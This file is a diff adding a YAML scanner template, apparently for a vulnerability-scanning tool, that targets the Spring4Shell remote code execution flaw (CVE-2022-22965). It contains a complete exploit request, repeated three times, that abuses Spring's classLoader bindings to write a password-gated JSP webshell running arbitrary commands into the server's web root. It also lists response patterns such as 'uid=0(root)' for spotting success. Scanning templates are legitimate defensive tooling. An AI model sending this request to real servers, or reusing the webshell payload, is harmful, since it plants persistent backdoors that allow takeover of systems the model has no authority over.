@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-6362'
+Name: 'Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）'
+CVEId: 'CVE-2022-22965'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/path/upload'
+    Headers: |-
+      Cookie: JSESSIONID=BE65B534335A5A2538624404C063B70C;
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: alex666
+      c0: %>//
+      c1: Runtime
+      c2: <%
+    PostData: |-
+      class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7bc2%7di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7b%20java.io.InputStream%20in%20%3d%20%25%7bc1%7di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3b%20int%20a%20%3d%20-1%3b%20byte%5b%5d%20b%20%3d%20new%20byte%5b2048%5d%3b%20while((a%3din.read(b))!%3d-1)%7b%20out.println(new%20String(b))%3b%20%7d%20%7d%20%25%7bc0%7di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps/ROOT&class.module.classLoader.resources.context.parent.pipeline.first.prefix=webshell&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat=
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ESpring框架RCE利用（快速笔记本笔记）%3C/h1%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3E第1步：在目标中找到某个接受Post/PUT方法的端点+编码您的有效负载（URL编码）%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /path/upload HTTP/1.1
+  Host: <redacted>
+  Origin: <redacted>
+  Cookie: JSESSIONID=BE65B534335A5A2538624404C063B70C; 
+  Content-Type: application/x-www-form-urlencoded
+  User-Agent: alex666
+  c0: %>//
+  c1: Runtime
+  c2: <%
+  Connection: close
+  class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7bc2%7di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7b%20java.io.InputStream%20in%20%3d%20%25%7bc1%7di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3b%20int%20a%20%3d%20-1%3b%20byte%5b%5d%20b%20%3d%20new%20byte%5b2048%5d%3b%20while((a%3din.read(b))!%3d-1)%7b%20out.println(new%20String(b))%3b%20%7d%20%7d%20%25%7bc0%7di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps/ROOT&class.module.classLoader.resources.context.parent.pipeline.first.prefix=webshell&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat=
+  %3C/pre%3E
+  %3Cp%3E第2步：使用Burp
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12721）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112721
+  https://github.com/alt3kx/CVE-2022-22965_PoC
+  https://github.com/BobTheShoplifter/Spring4Shell-POC
+  https://spring.io/blog/2022/03/31/spring-framework-rce-early-announcement
+  https://user-images.githubusercontent.com/3140111/161103421-31e0e81a-29bf-42e9-ae55-282ca5e9adc2.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）
+    Description: |
+      【语料描述】Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ESpring框架RCE利用（快速笔记本笔记）%3C/h1%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3E第1步：在目标中找到某个接受Post/PUT方法的端点+编码您的有效负载（URL编码）%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /path/upload HTTP/1.1
+      Host: <redacted>
+      Origin: <redacted>
+      Cookie: JSESSIONID=BE65B534335A5A2538624404C063B70C; 
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: alex666
+      c0: %>//
+      c1: Runtime
+      c2: <%
+      Connection: close
+      class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7bc2%7di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7b%20java.io.InputStream%20in%20%3d%20%25%7bc1%7di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3b%20int%20a%20%3d%20-1%3b%20byte%5b%5d%20b%20%3d%20new%20byte%5b2048%5d%3b%20while((a%3din.read(b))!%3d-1)%7b%20out.println(new%20String(b))%3b%20%7d%20%7d%20%25%7bc0%7di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps/ROOT&class.module.classLoader.resources.context.parent.pipeline.first.prefix=webshell&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat=
+      %3C/pre%3E
+      %3Cp%3E第2步：使用Burp
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12721）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12721)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12721). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
